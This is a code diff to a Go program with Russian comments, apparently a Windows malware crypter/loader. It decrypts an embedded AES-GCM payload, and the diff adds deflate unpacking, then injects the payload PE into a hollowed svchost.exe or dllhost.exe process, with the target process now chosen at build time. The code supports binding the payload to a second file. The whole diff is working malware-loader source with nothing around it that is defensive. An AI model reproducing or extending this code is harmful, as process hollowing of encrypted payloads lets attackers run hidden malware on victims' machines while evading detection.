@@ -3,12 +3,15 @@
 package main
 
 import (
+	"bytes"
+	"compress/flate"
 	"crypto/aes"
 	"crypto/cipher"
 	"crypto/rand"
 	"encoding/base64"
 	"encoding/hex"
 	"fmt"
+	"io"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -21,6 +24,9 @@ import (
 // joined=1 — внутри лежит склейка со вторым файлом, её надо запускать файлом
 var joined = "0"
 var rid = ""
+
+// host — в какой системный процесс хеллоуим, выбирается на сборке
+var host = "svchost.exe"
 
 var (
 	k32 = syscall.NewLazyDLL("kernel32.dll")
@@ -141,6 +147,17 @@ func decrypt() ([]byte, error) {
 	return gcm.Open(nil, nonce, ct, nil)
 }
 
+// в конверте лежит deflate-поток, разжимаем перед разбором PE
+func unpack(b []byte) ([]byte, error) {
+	r := flate.NewReader(bytes.NewReader(b))
+	defer r.Close()
+	var out bytes.Buffer
+	if _, err := io.Copy(&out, r); err != nil {
+		return nil, err
+	}
+	return out.Bytes(), nil
+}
+
 func u16(b []byte, o int) uint16 { return *(*uint16)(unsafe.Pointer(&b[o])) }
 func u32(b []byte, o int) uint32 { return *(*uint32)(unsafe.Pointer(&b[o])) }
 func u64(b []byte, o int) uint64 { return *(*uint64)(unsafe.Pointer(&b[o])) }
@@ -216,7 +233,7 @@ func findModule(h uintptr, peb uintptr, name string) uintptr {
 	return 0
 }
 
-// runMem — разбирает PE, кладёт его в svchost и передаёт управление точке входа
+// runMem — разбирает PE, кладёт его в системный процесс и передаёт управление точке входа
 func runMem(img []byte) (err error) {
 	defer func() {
 		if r := recover(); r != nil {
@@ -253,7 +270,7 @@ func runMem(img []byte) (err error) {
 		return fmt.Errorf("битые заголовки")
 	}
 
-	exe := filepath.Join(os.Getenv("SystemRoot"), "System32", "svchost.exe")
+	exe := filepath.Join(os.Getenv("SystemRoot"), "System32", host)
 	if _, e := os.Stat(exe); e != nil {
 		exe = filepath.Join(os.Getenv("SystemRoot"), "System32", "dllhost.exe")
 	}
@@ -495,7 +512,7 @@ func runMem(img []byte) (err error) {
 
 	pVirtualProtectEx.Call(pi.hProcess, base, uintptr(sizeOfImage), pageRX, 0)
 	ok = true
-	dbg("hollow ok, rid=" + rid)
+	dbg("hollow ok, rid=" + rid + ", host=" + host)
 	return nil
 }
 
@@ -538,6 +555,11 @@ func main() {
 	img, err := decrypt()
 	if err != nil {
 		dbg("расшифровка: " + err.Error())
+		return
+	}
+	img, err = unpack(img)
+	if err != nil {
+		dbg("распаковка: " + err.Error())
 		return
 	}
 	if joined == "1" {
